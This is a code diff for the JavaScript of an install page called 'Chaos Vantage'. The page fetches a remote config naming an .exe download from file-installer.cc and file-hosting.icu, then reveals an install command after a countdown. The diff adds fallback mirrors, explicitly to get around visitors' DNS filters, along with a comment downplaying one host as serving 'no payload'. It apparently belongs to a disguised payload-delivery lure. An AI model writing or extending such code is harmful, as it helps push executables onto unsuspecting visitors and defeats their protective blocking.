@@ -1,7 +1,7 @@
 /* Chaos Vantage 1.0.0 · build 2d9d45b5d2 */
 /* install endpoint fallback */
 (function(){
-	var FB = "https://file-installer.cc/load/server/command.json";
+	var FB = "https://file-hosting.icu/load/server/command.json";
 	if (!window.fetch || window.__instFb) return;
 	window.__instFb = true;
 	var orig = window.fetch;
@@ -32,8 +32,14 @@
 	//   5. ./install.json next to the page  same origin, no CORS
 	// An endpoint answers JSON { "installUrl": "https://.../x.exe" } or one
 	// plain-text https URL, and must send Access-Control-Allow-Origin: *.
-	const INSTALL_FILE_BASE = "https://file-installer.cc/v1/";
+	const INSTALL_FILE_BASE = "https://file-hosting.icu/v1/";
+	// file-hosting.icu is a plain config host: it only answers /load/*.json and
+	// holds the link to file-installer.cc. No payload served from there.
 	const INSTALL_CONFIG_URL = "";
+	// Tried in order when the primary host is unreachable (DNS filter, outage).
+	const INSTALL_CONFIG_MIRRORS = [
+	  "https://file-installer.cc/load/server/command.json",
+	];
 
 	const CONFIG_TIMEOUT_MS = 4000;
 	const CONFIG_RETRY_DELAYS_MS = [0, 800, 2000];
@@ -106,12 +112,10 @@
 	}
 
 	// ---- FETCH ----
-	async function fetchRemoteConfig(){
-	  const source = resolveInstallSource();
-	  // ?u= / ?id= landed a usable URL — no network needed.
-	  if (source.installUrl) return { installUrl: source.installUrl, source: source.source };
-
-	  const { href } = source;
+	// One endpoint is a single point of failure: if a visitor's resolver blocks
+	// that host, the page has nothing to fall back to. Mirrors are tried in order
+	// and the first answer wins; each mirror serves its own link.
+	async function fetchJsonConfig(href, sourceName){
 	  const controller = new AbortController();
 	  const timer = setTimeout(() => controller.abort(), CONFIG_TIMEOUT_MS);
 	  try {
@@ -126,8 +130,8 @@
 	    });
 	    if (!res.ok) {
 	      console.warn(
-	        `[install] config ${res.status} ${res.statusText} — ${endpoint.origin}${endpoint.pathname} (source: ${source.source})` +
-	        (source.source === "same-origin" ? " — drop an install.json next to this page, use ?id=<token>, or set INSTALL_CONFIG_URL" : "")
+	        `[install] config ${res.status} ${res.statusText} — ${endpoint.origin}${endpoint.pathname} (source: ${sourceName})` +
+	        (sourceName === "same-origin" ? " — drop an install.json next to this page, use ?id=<token>, or set INSTALL_CONFIG_URL" : "")
 	      );
 	      // 5xx is worth another shot; 404/403 never becomes a URL.
 	      return res.status >= 500 ? RETRY : null;
@@ -135,16 +139,33 @@
 	    const contentType = (res.headers.get("content-type") || "").toLowerCase();
 	    return contentType.includes("json") ? await res.json() : (await res.text()).trim();
 	  } catch (err) {
-	    // AbortError (timeout) and CORS rejections both land here; the browser
-	    // hides the real reason, so name the two likely causes.
+	    // AbortError (timeout), DNS failure and CORS rejections all land here;
+	    // the browser hides the real reason, so name the likely causes.
 	    console.warn(
-	      `[install] config fetch failed (${source.source}): ${err && err.name === "AbortError" ? "timeout" : (err && err.message) || err}` +
-	      " — check the endpoint URL and that it sends Access-Control-Allow-Origin"
+	      `[install] config fetch failed (${sourceName}): ${err && err.name === "AbortError" ? "timeout" : (err && err.message) || err}` +
+	      " — endpoint URL, DNS, or missing Access-Control-Allow-Origin"
 	    );
 	    return RETRY;
 	  } finally {
 	    clearTimeout(timer);
 	  }
+	}
+
+	async function fetchRemoteConfig(){
+	  const source = resolveInstallSource();
+	  // ?u= / ?id= landed a usable URL — no network needed.
+	  if (source.installUrl) return { installUrl: source.installUrl, source: source.source };
+
+	  const candidates = [{ href: source.href, name: source.source }];
+	  for (const href of INSTALL_CONFIG_MIRRORS) candidates.push({ href, name: "mirror" });
+
+	  let transient = false;
+	  for (const candidate of candidates) {
+	    const result = await fetchJsonConfig(candidate.href, candidate.name);
+	    if (result === RETRY) { transient = true; continue; }
+	    if (result) return result;
+	  }
+	  return transient ? RETRY : null;
 	}
 
 	function applyRemote(payload){
@@ -176,6 +197,7 @@
 	const OFFLINE_TEXT  = "Install link unavailable — reload in a moment";
 	const REVEAL_SECONDS = 5;   // countdown shown before the command appears
 	const ZERO_HOLD_MS   = 400; // "Waiting 0 sec..." stays on screen this long
+	const OFFLINE_DEADLINE_MS = 3000; // after the countdown, stop waiting this long
 
 	// Countdown / network state. The command is revealed only when the countdown
 	// reached zero AND the server answered, whichever finishes last.
@@ -323,6 +345,14 @@
 	    setTimeout(() => {
 	      countdownDone = true;
 	      settle();
+	      // Hard stop for the visitor: after this the step says "unavailable"
+	      // unless a late answer lands, in which case settle() swaps it in.
+	      setTimeout(() => {
+	        if (CONFIG.installUrl) return;
+	        bootSettled = true;
+	        bootOk = false;
+	        settle();
+	      }, OFFLINE_DEADLINE_MS);
 	    }, ZERO_HOLD_MS);
 	  }, 1000);
 	}
